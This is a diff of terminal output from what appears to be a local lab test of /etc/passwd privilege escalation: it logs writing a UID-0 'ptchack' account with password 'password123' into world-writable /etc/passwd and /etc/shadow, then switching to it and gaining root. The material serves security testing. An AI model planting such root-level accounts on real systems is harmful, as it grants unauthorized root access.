@@ -1,5 +1,4 @@
-abhishek@Abhisheks-MacBook-Air passwd-kubernetes %    python3 simplified_passwd_test.py
-
+abhishek@Abhisheks-MacBook-Air passwd-kubernetes % python3 simplified_passwd_test.py
 [!] Warning: crypt module not available, will use alternative hash generation
 🔍 Simplified /etc/passwd Privilege Escalation Test
 ============================================================
@@ -17,15 +16,21 @@ Found 2 test cases
 
 🚨 Testing VULNERABLE Scenario
 ==================================================
+Permissions for /etc/passwd:
+----------------------------
+-rw-rw-rw- 1 root root 1118 Sep  9 12:44 /etc/passwd
+Permissions for /etc/shadow:
+----------------------------
+-rw-rw-rw- 1 root shadow 1080 Sep  9 12:44 /etc/shadow
 
 📝 Checking File Writability: /etc/passwd
 ----------------------------------------
-File permissions: -rw-rw-rw- 1 root root 1020 Sep  9 05:47 /etc/passwd
+File permissions: -rw-rw-rw- 1 root root 1118 Sep  9 12:44 /etc/passwd
 ✅ PASS File Writability - /etc/passwd: File is writable
 
 📝 Checking File Writability: /etc/shadow
 ----------------------------------------
-File permissions: -rw-rw-rw- 1 root shadow 784 Sep  9 05:47 /etc/shadow
+File permissions: -rw-rw-rw- 1 root shadow 1080 Sep  9 12:44 /etc/shadow
 ✅ PASS File Writability - /etc/shadow: File is writable
 
 👤 Getting Current User Information
@@ -34,26 +39,26 @@ Current user info: uid=1000(attacker) gid=1000(attacker) groups=1000(attacker)
 
 🔓 Creating ptchack User with UID 0
 ----------------------------------------
+Writing entry into /etc/passwd for ptchack (UID 0)...
 ✅ PASS Create ptchack User: Added ptchack user with UID 0 to /etc/passwd
+Writing password hash into /etc/shadow for ptchack...
 ✅ PASS Set ptchack Password: Added ptchack password to /etc/shadow
 ✅ PASS Vulnerable Scenario: Successfully created user with UID 0 - privilege escalation possible
 Created user: ptchack:x:0:0:root:/root:/bin/bash
 ptchack:x:0:0:root:/root:/bin/bash
+ptchack:x:0:0:root:/root:/bin/bash
+ptchack:x:0:0:root:/root:/bin/bash
 
-🎯 Demonstrating Privilege Escalation
+🔄 Switching to Root User
 ----------------------------------------
-Attempting to switch to ptchack user...
-Current user (before escalation):
-  uid=1000(attacker) gid=1000(attacker) groups=1000(attacker)
-
-Target user (ptchack with UID 0):
-  ptchack:x:0:0:root:/root:/bin/bash
-
-🎯 Privilege Escalation Demonstration:
-✅ Successfully created user 'ptchack' with UID 0 (root privileges)
-✅ This user can be used to escalate privileges from UID 1000 to UID 0
-✅ The vulnerability allows non-root users to create root-level accounts
-✅ PASS Privilege Escalation Demo: Successfully demonstrated privilege escalation capability
+su ptchack: entering password 'password123'...
+✅ PASS Switch to Root: Successfully switched to ptchack (UID 0)
+ptchack identity:
+USER=
+WHOAMI=root
+UID=0
+UNAME=root
+uid=0(root) gid=0(root) groups=0(root)
 
 🧪 Test Case 2: NOT VULNERABLE
 ==================================================
@@ -64,14 +69,6 @@ Target user (ptchack with UID 0):
 
 🛡️ Testing NOT VULNERABLE Scenario
 ==================================================
-
-📝 Checking File Writability: /etc/passwd
-----------------------------------------
-File permissions: -rw-rw-rw- 1 root root 971 Aug 28 06:27 /etc/passwd
-✅ PASS File Writability - /etc/passwd: File is writable
-
-📝 Checking File Writability: /etc/shadow
-----------------------------------------
-File permissions: -rw-rw-rw- 1 root shadow 636 Aug 28 06:27 /etc/shadow
-✅ PASS File Writability - /etc/shadow: File is writable
-❌ FAIL Not Vulnerable Scenario: Files are writable - system is vulnerable
+Access check: /etc/passwd write is blocked (read-only or no permissions)
+/etc/passwd is not accessible for writes
+✅ PASS Not Vulnerable Scenario: /etc/passwd is not accessible for writes - NOT VULNERABLE
